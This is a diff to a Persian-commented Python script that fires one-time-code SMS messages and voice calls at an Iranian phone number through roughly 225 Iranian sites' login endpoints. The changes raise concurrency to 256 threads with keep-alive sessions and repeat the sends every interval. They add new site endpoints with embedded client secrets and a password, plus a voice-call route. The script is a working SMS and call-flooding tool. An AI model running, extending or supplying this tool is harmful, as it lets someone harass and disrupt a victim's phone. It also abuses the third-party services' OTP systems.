@@ -1,7 +1,7 @@
 #!/usr/bin/env python3
 """ارسال کد ورود یک‌بارمصرف (OTP) به شماره موبایل ایرانی: هم پیامک، هم تماس.
 
-سایت‌ها: ۲۱۲ سایت ایرانی (دیجی‌کالا، اسنپ، ترب، شیپور، علی‌بابا، تپسی،
+سایت‌ها: ۲۲۵ سایت ایرانی (دیجی‌کالا، اسنپ، ترب، شیپور، علی‌بابا، تپسی،
 مخابرات من، گپ، نماوا، پاکلین، اکالا، اسنپ‌فود، جاباما، بهترینو، دیوار، لندو،
 فیلم‌نت، بیمه‌بازار، زودکس، اسنپ مارکت، اسنپ دکتر، هوال وکیل، باما، فیدیبو، شب،
 اتاقک، طاقچه، خانومی، ژاکت، کتاب‌راه، موبیت، سیب‌بانک، الوپیک سفیر، دیجی‌پی،
@@ -45,15 +45,18 @@ __VIEWSTATE را از فرم ورود می‌گیرد و بعد شماره را 
 برای هر شماره جداگانه و پشت سر هم ارسال و گزارش می‌شود.
 
 ارسال هم‌زمان است: همهٔ سایت‌ها و کانال‌ها با هم و در چند نخ فرستاده می‌شوند
-(تا MAX_WORKERS=128 درخواست در یک لحظه). عددی که برای «فاصله» می‌دهید فاصلهٔ
-تکرار همان سایت است، پس با فاصلهٔ ۱ ثانیه همهٔ APIها هم‌زمان پیام می‌فرستند و
-هر ثانیه یک بار تکرار می‌شود، نه اینکه یکی‌یکی پشت سر هم بروند.
+(تا MAX_WORKERS=256 درخواست در یک لحظه؛ با متغیر محیطی OTP_WORKERS قابل تغییر است،
+مثلاً OTP_WORKERS=512). عددی که برای «فاصله» می‌دهید فاصلهٔ تکرار همان سایت است، پس
+با فاصلهٔ ۱ ثانیه همهٔ APIها هم‌زمان پیام می‌فرستند و هر ثانیه یک بار تکرار می‌شود.
+هر نخ اتصال HTTPS خود را باز نگه می‌دارد (keep-alive) تا هندشیک TLS تکرار نشود و
+تایم‌اوت هر درخواست ۴ ثانیه برای اتصال و ۱۰ ثانیه برای پاسخ است.
 
 اگر آدرس یا شکل درخواست یکی از سایت‌ها عوض شود، اسکریپت خودکار سراغ
 آدرس‌های جایگزین همان سایت (و در نهایت لیست آنلاین) می‌رود.
 """
 
 import json
+import os
 import random
 import re
 import sys
@@ -63,6 +66,7 @@ import uuid
 from pathlib import Path
 
 import requests
+from requests.adapters import HTTPAdapter
 
 # ---------- رنگ‌ها و ظاهر ----------
 
@@ -125,7 +129,7 @@ CHANNEL_TITLE = {
     "whatsapp": "واتساپ",
 }
 
-MAX_WORKERS = 128   # چند درخواست هم‌زمان فرستاده شود
+MAX_WORKERS = int(os.environ.get("OTP_WORKERS", "256") or 256)
 
 
 def show_banner() -> None:
@@ -388,7 +392,13 @@ SITES = [
                  "Referer": "https://jabama.com/"},
                 payload={"mobile": "{local}"}),
         ],
-        "call": [],
+        "call": [
+            req("POST", "https://gw.jabama.com/api/taraaz/v1/user/auth"
+                "/speak-otp/{local}",
+                {"Accept": "application/json",
+                 "Origin": "https://jabama.com",
+                 "Referer": "https://jabama.com/auth"}),
+        ],
     },
     {
         "id": "behtarino",
@@ -3239,6 +3249,203 @@ SITES = [
         ],
         "call": [],
     },
+    {
+        "id": "talasea",
+        "name": "تالاسیا",
+        "remote": "Talasea",
+        "sms": [
+            req("POST", "https://api.talasea.app/api/auth/sentOTP",
+                {**JSON, "platform": "webClient",
+                 "Origin": "https://talasea.app",
+                 "Referer": "https://talasea.app/"},
+                payload={"phoneNumber": "{local}"}),
+        ],
+        "call": [],
+    },
+    {
+        "id": "noghresea",
+        "name": "نغرسه",
+        "remote": "Noghresea",
+        "sms": [
+            req("POST", "https://api.noghresea.ir/api/auth/sentOTP",
+                {**JSON, "Origin": "https://noghresea.ir",
+                 "Referer": "https://noghresea.ir/"},
+                payload={"phoneNumber": "{local}"}),
+        ],
+        "call": [],
+    },
+    {
+        "id": "wallgold",
+        "name": "وال گلد",
+        "remote": "WallGold",
+        "sms": [
+            req("POST", "https://api.wallgold.ir/api/v1/auth/otp/send",
+                {**JSON, "Origin": "https://wallgold.ir",
+                 "Referer": "https://wallgold.ir/"},
+                payload={"mobileNumber": "{local}", "action": "signup",
+                         "platform": "web"}),
+        ],
+        "call": [],
+    },
+    {
+        "id": "saraf",
+        "name": "صراف",
+        "remote": "Saraf",
+        "sms": [
+            req("POST", "https://api.saraf.app/v2/account/login",
+                {**JSON, "x-device-type": "web",
+                 "Origin": "https://trader.saraf.app",
+                 "Referer": "https://trader.saraf.app/"},
+                payload={"phone": "{local}", "inviteKey": None}),
+        ],
+        "call": [],
+    },
+    {
+        "id": "ariamedic",
+        "name": "آریا مدیک",
+        "remote": "AriaMedic",
+        "sms": [
+            req("POST", "https://ariamedic.com/auth/login/send-code",
+                {**JSON, "Origin": "https://ariamedic.com",
+                 "Referer": "https://ariamedic.com/auth/login"},
+                payload={"phone": "{local}"}),
+        ],
+        "call": [],
+    },
+    {
+        "id": "anar",
+        "name": "آنار استور",
+        "remote": "Anar",
+        "sms": [
+            req("POST", "https://anar-store.ir/api/v1/sessions"
+                "/login_request",
+                {**JSON, "Origin": "https://anar-store.ir",
+                 "Referer": "https://anar-store.ir/"},
+                payload={"mobile_phone": "{local}"}),
+        ],
+        "call": [],
+    },
+    {
+        "id": "drdr",
+        "name": "دکتر دکتر",
+        "remote": "DrDr",
+        "sms": [
+            req("POST", "https://drdr.ir/api/v3/auth/login/mobile/init/",
+                {**JSON, "client-id": "f60d5037-b7ac-404a-9e3a-a263fd9f8054",
+                 "Origin": "https://drdr.ir", "Referer": "https://drdr.ir/"},
+                payload={"mobile": "{local}"}),
+        ],
+        "call": [],
+    },
+    {
+        "id": "sibirani",
+        "name": "سیب ایرانی",
+        "remote": "SibIrani",
+        "sms": [
+            req("POST", "https://sandbox.sibirani.com/api/v1/developer"
+                "/generator-inv-token",
+                {**JSON, "Origin": "https://developer.sibirani.com",
+                 "Referer": "https://developer.sibirani.com/"},
+                payload={"username": "{local}"}),
+        ],
+        "call": [],
+    },
+    {
+        "id": "honarticket",
+        "name": "هنر تیکت",
+        "remote": "HonarTicket",
+        "sms": [
+            req("POST", "https://user.zirbana.com/v2/register",
+                {**FORM, "Origin": "https://www.honarticket.com",
+                 "Referer": "https://www.honarticket.com/"},
+                data={"mobile": "{local}", "client_id": "19",
+                      "client_secret":
+                          "jEdE7yt8EjNcyzYkNPyaAACMjVfYkmIi3vvifpiG"}),
+        ],
+        "call": [],
+    },
+    {
+        "id": "goldbaan",
+        "name": "گلدبان",
+        "remote": "Goldbaan",
+        "sms": [
+            req("POST", "https://api.goldbaan.ir/api/auth/check",
+                {**JSON, "Origin": "https://goldbaan.ir",
+                 "Referer": "https://goldbaan.ir/"},
+                payload={"phone": "{local}"}),
+        ],
+        "call": [],
+    },
+    {
+        "id": "talapp",
+        "name": "طلاپ",
+        "remote": "Talapp",
+        "sms": [
+            req("POST", "https://market.talapp.ir/api/register",
+                {**JSON, "Origin": "https://market.talapp.ir",
+                 "Referer": "https://market.talapp.ir/"},
+                payload={
+                    "device_id": "Mozilla/5.0 (Linux; Android 6.0; "
+                                 "Nexus 5 Build/MRA58N) AppleWebKit/537.36",
+                    "model": "web", "phone": "{local}",
+                    "password": "Soheil83"}),
+        ],
+        "call": [],
+    },
+    {
+        "id": "chareservice",
+        "name": "چاره سرویس",
+        "remote": "ChareService",
+        "sms": [
+            {
+                "seq": [
+                    req("GET", "https://chareservice.ir/auth/",
+                        {"Accept": "text/html"},
+                        extract={
+                            "nonce": 're:CompanyAuth\\s*=\\s*\\{[^}]'
+                                     '{0,500}nonce["\']?\\s*[:=]\\s*'
+                                     '["\']([a-f0-9]+)',
+                        }),
+                    req("POST", "https://chareservice.ir/wp-admin"
+                        "/admin-ajax.php",
+                        {**FORM, "X-Requested-With": "XMLHttpRequest",
+                         "Origin": "https://chareservice.ir",
+                         "Referer": "https://chareservice.ir/auth/"},
+                        data={"action": "company_send_otp",
+                              "nonce": "{nonce}", "phone": "{local}",
+                              "action_type": "login"}),
+                ]
+            },
+        ],
+        "call": [],
+    },
+    {
+        "id": "saat24",
+        "name": "ساعت ۲۴",
+        "remote": "Saat24",
+        "sms": [
+            {
+                "seq": [
+                    req("GET", "https://saat24.co/",
+                        {"Accept": "text/html"},
+                        extract={
+                            "nonce": 're:var\\s+SL\\s*=\\s*\\{[^}]'
+                                     '{0,800}nonce["\']?\\s*[:=]\\s*'
+                                     '["\']([a-f0-9]+)',
+                        }),
+                    req("POST", "https://saat24.co/wp-admin"
+                        "/admin-ajax.php",
+                        {"Accept": "*/*", "Origin": "https://saat24.co",
+                         "Referer": "https://saat24.co/",
+                         "X-Requested-With": "XMLHttpRequest"},
+                        files={"action": (None, "sl_send_otp"),
+                               "nonce": (None, "{nonce}"),
+                               "input": (None, "{local}")}),
+                ]
+            },
+        ],
+        "call": [],
+    },
 ]
 
 # ---------- لیست آنلاین (پشتیبان) ----------
@@ -3251,10 +3458,15 @@ REMOTE_CACHE = Path(__file__).with_name("otp_apis_cache.json")
 _remote = None
 
 
-def remote_entries(site: dict, channel: str) -> list:
-    """ورودی‌های یک سایت در یک کانال از لیست آنلاین (اگر قابل دریافت باشد)."""
+_REMOTE_LOCK = threading.Lock()
+
+
+def _load_remote() -> list:
+    """لیست آنلاین را فقط یک بار (با قفل، تا چند نخ هم‌زمان دانلودش نکنند) می‌گیرد."""
     global _remote
-    if _remote is None:
+    with _REMOTE_LOCK:
+        if _remote is not None:
+            return _remote
         _remote = []
         try:
             fresh = (
@@ -3264,7 +3476,7 @@ def remote_entries(site: dict, channel: str) -> list:
             if fresh:
                 _remote = json.loads(REMOTE_CACHE.read_text("utf-8"))
             else:
-                resp = requests.get(REMOTE_LIST_URL, timeout=15)
+                resp = _http().get(REMOTE_LIST_URL, timeout=(4, 10))
                 resp.raise_for_status()
                 _remote = resp.json()
                 try:
@@ -3277,13 +3489,19 @@ def remote_entries(site: dict, channel: str) -> list:
                     _remote = json.loads(REMOTE_CACHE.read_text("utf-8"))
             except Exception:
                 _remote = []
-    if not isinstance(_remote, list):
+    return _remote
+
+
+def remote_entries(site: dict, channel: str) -> list:
+    """ورودی‌های یک سایت در یک کانال از لیست آنلاین (اگر قابل دریافت باشد)."""
+    data = _load_remote()
+    if not isinstance(data, list):
         return []
 
     base = str(site.get("remote") or "").lower()
     names = {base, base + " (call)"} if channel == "call" else {base}
     out = []
-    for e in _remote:
+    for e in data:
         if (
             isinstance(e, dict)
             and e.get("enabled", True)
@@ -3455,12 +3673,28 @@ def _extract_values(step: dict, content: bytes):
     return out
 
 
+_local = threading.local()
+
+
+def _http() -> requests.Session:
+    """برای هر نخ یک Session با اتصال باز (keep-alive) تا TLS دوباره ساخته نشود."""
+    sess = getattr(_local, "session", None)
+    if sess is None:
+        sess = requests.Session()
+        adapter = HTTPAdapter(pool_connections=16, pool_maxsize=128,
+                              max_retries=0)
+        sess.mount("http://", adapter)
+        sess.mount("https://", adapter)
+        _local.session = sess
+    return sess
+
+
 def _send_once(r: dict, phone: str, ctx: dict | None = None,
                session: requests.Session | None = None):
     r = fill(r, phone, ctx)
     headers = dict(DEFAULT_HEADERS)
     headers.update(r.get("headers") or {})
-    kwargs = {"headers": headers, "timeout": 15}
+    kwargs = {"headers": headers, "timeout": (4, 10)}
     if "payload" in r:
         kwargs["json"] = r["payload"]
         headers.setdefault("Content-Type", "application/json")
@@ -3475,7 +3709,7 @@ def _send_once(r: dict, phone: str, ctx: dict | None = None,
     if "params" in r:
         kwargs["params"] = r["params"]
 
-    client = session or requests
+    client = session or _http()
     try:
         resp = client.request(r.get("method", "POST").upper(), r["url"], **kwargs)
     except requests.RequestException as e:
@@ -3644,6 +3878,7 @@ def run_number(phone: str, sites: list, count: int, interval: float) -> tuple[in
     jobs = [(site, ch) for site in sites for ch in CHANNELS if site.get(ch)]
     preferred: dict = {}
     total = count * len(jobs)
+    t0 = time.time()
 
     print()
     say(f"{BOLD}شماره: {phone}   |   {phone[1:]}   |   +98{phone[1:]}{RESET}", CYAN)
@@ -3715,6 +3950,12 @@ def run_number(phone: str, sites: list, count: int, interval: float) -> tuple[in
     for timer in timers:
         timer.join()
 
+    elapsed = max(time.time() - t0, 0.001)
+    say(
+        f"{DIM}  زمان: {elapsed:.1f} ثانیه  |  "
+        f"{total / elapsed:.1f} درخواست در ثانیه{RESET}",
+        DIM,
+    )
     show_report(sites, stats)
 
     sent = sum(st[ch]["ok"] for st in stats.values() for ch in CHANNELS)
